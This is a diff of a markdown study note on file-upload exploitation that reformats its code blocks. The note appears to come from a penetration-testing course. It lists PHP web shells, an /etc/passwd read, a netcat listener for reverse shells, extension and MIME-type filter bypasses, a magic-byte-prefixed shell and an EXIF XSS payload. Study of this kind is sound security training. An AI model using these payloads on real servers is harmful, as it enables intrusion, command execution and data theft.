@@ -27,8 +27,9 @@ Covers exploiting file upload functionality end-to-end: identifying the back-end
 ## Tools & Commands
 Official module cheatsheet, extended with commands demonstrated across all 11 sections:
 
-```
 ### Web Shells
+
+```
 <?php echo file_get_contents('/etc/passwd'); ?>                       # basic PHP file read
 <?php system('hostname'); ?>                                          # basic PHP command execution
 <?php system($_REQUEST['cmd']); ?>                                     # basic PHP web shell (GET or POST "cmd" param)
@@ -40,17 +41,26 @@ nc -lvnp OUR_PORT                                                      # listene
 # pentestmonkey PHP reverse shell:             https://github.com/pentestmonkey/php-reverse-shell
 # SecLists Web-Shells collection:              https://github.com/danielmiessler/SecLists/tree/master/Web-Shells
 # (PwnBox location: /opt/useful/seclists/Web-Shells)
+```
 
 ### Identifying Web Framework
+
+```
 # Visit /index.php, /index.asp, /index.aspx etc. and see which resolves to the same page
 # Or use the Wappalyzer browser extension to fingerprint server/language/OS
+```
 
 ### Client-Side Bypass
+
+```
 # CTRL+SHIFT+C -- open page inspector to find/disable client-side JS validation (e.g. delete the onchange="checkFile(this)" handler)
 # CTRL+SHIFT+K -- open browser console to inspect a validation function's source (type its name)
 # Or: intercept the raw upload request with Burp and edit filename/content/Content-Type directly
+```
 
 ### Blacklist Bypass
+
+```
 shell.phtml                                                             # uncommon but still-executable PHP extension (often still PHP-handled by Apache)
 shell.pHp                                                               # case manipulation against a case-sensitive blacklist (works on Windows, case-insensitive FS)
 # Fuzz surviving extensions: Burp Intruder on the filename extension, using a PHP-extensions wordlist, un-tick URL-encoding for the dot
@@ -58,8 +68,11 @@ shell.pHp                                                               # case m
 # PHP extensions:  https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Upload%20Insecure%20Files/Extension%20PHP/extensions.lst
 # ASP extensions:  https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files/Extension%20ASP
 # Web extensions:  https://github.com/danielmiessler/SecLists/blob/master/Discovery/Web-Content/web-extensions.txt
+```
 
 ### Whitelist Bypass
+
+```
 shell.jpg.php                                                           # double extension (unanchored regex only checks "contains")
 shell.php.jpg                                                           # reverse double extension (exploits a misconfigured Apache FilesMatch handler lacking its own trailing $)
 
@@ -74,8 +87,11 @@ for char in '%20' '%0a' '%00' '%0d0a' '/' '.\\' '.' '…' ':'; do
 done
 # shell.php%00.jpg       -- null byte truncation (PHP <= 5.X)
 # shell.aspx:.jpg        -- Windows ADS colon trick, writes as shell.aspx
+```
 
 ### Content-Type / MIME-Type Bypass
+
+```
 wget https://raw.githubusercontent.com/danielmiessler/SecLists/refs/heads/master/Discovery/Web-Content/web-all-content-types.txt
 cat web-all-content-types.txt | grep 'image/' > image-content-types.txt           # narrow Content-Type wordlist to the allowed category
 echo "GIF8" > text.jpg && file text.jpg                                 # confirm MIME re-detection via magic bytes (text.jpg: GIF image data)
@@ -84,8 +100,11 @@ echo 'GIF8<?php system($_GET["cmd"]); ?>' > shell.php                    # prepe
 # Reference lists:
 # Content-Types:    https://github.com/danielmiessler/SecLists/blob/master/Discovery/Web-Content/web-all-content-types.txt
 # File signatures:  https://en.wikipedia.org/wiki/List_of_file_signatures
+```
 
 ### Limited-Upload Attacks
+
+```
 exiftool -Comment=' "><img src=1 onerror=alert(window.origin)>' HTB.jpg  # inject XSS into EXIF metadata (triggers if app displays it)
 
 # SVG XSS payload:
